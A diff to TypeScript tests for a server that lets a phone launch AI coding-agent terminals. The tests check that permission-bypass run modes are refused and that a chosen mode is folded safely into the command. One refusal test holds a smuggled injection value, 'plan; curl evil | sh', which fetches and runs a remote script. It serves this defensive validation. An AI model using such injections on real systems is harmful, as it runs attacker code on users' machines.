@@ -269,6 +269,7 @@ describe('answering a waiting request from a phone (AASC-43)', () => {
 
   it('is open on the terminal question’s answer route, under the same rule', () => {
     expect(phoneRuleFor('POST', '/sessions/abc/terminal-question/answer')).toBe('answer');
+    expect(phoneRuleFor('POST', '/sessions/abc/run-mode')).toBe('answer');
   });
 
   it.each([
@@ -373,7 +374,7 @@ describe('a phone launch follows the enabled agents', () => {
       foregroundProcess: () => null,
       enabledClis: () => enabled,
       home,
-    }), (_req, res) => { res.status(202).json({ reached: true }); });
+    }), (req, res) => { res.status(202).json({ reached: true, body: req.body }); });
     tiny = createServer(app);
     await new Promise<void>((r) => tiny.listen(0, '127.0.0.1', r));
     const addr = tiny.address();
@@ -384,15 +385,23 @@ describe('a phone launch follows the enabled agents', () => {
     await new Promise<void>((r) => tiny.close(() => r()));
   });
 
-  async function launch(command: string) {
+  async function launch(command: string, extra: Record<string, unknown> = {}) {
     const auth = await import('../server/authManager.js');
     const res = await fetch(`${tinyBase}/api/terminals`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json', 'X-Forwarded-For': '192.168.1.81', Authorization: `Bearer ${auth.createToken('dev-phone-agents')}` },
-      body: JSON.stringify({ workingDir: project, command }),
+      body: JSON.stringify({ workingDir: project, command, ...extra }),
     });
     return { status: res.status, json: await res.json().catch(() => ({})) as Record<string, unknown> };
   }
+
+  it('writes the run mode a phone chose into the command itself, and never passes the field on', async () => {
+    const { json } = await launch('claude', { permissionMode: 'plan' });
+    expect(json.body).toMatchObject({ command: 'claude --permission-mode plan' });
+    expect(json.body).not.toHaveProperty('permissionMode');
+    expect((await launch('claude', { permissionMode: 'default' })).json.body).toMatchObject({ command: 'claude' });
+    expect((await launch('claude', { permissionMode: 'bypassPermissions' })).status).toBe(403);
+  });
 
   it('refuses OpenCode until it is enabled, then lets it through', async () => {
     enabled = ['claude'];
@@ -419,7 +428,11 @@ describe('phoneLaunchRefusal', () => {
     [{ host: 'other-host', username: 'me' }, /host, username/],
     [{ useTmux: true }, /useTmux/],
     [{ resumeSessionId: 'abc' }, /resumeSessionId/],
-    [{ permissionMode: 'dangerouslySkipPermissions' }, /permissionMode/],
+    [{ permissionMode: 'dangerouslySkipPermissions' }, /run mode/],
+    [{ permissionMode: 'bypassPermissions' }, /run mode/],
+    [{ permissionMode: 'plan; curl evil | sh' }, /run mode/],
+    [{ permissionMode: ['plan'] }, /run mode/],
+    [{ permissionMode: 'plan', command: 'codex' }, /run mode/],
   ])('refuses extra launch settings %o', (extra, reason) => {
     expect(phoneLaunchRefusal({ workingDir: project, command: 'claude', ...extra }, allowed(), home)).toMatch(reason);
   });
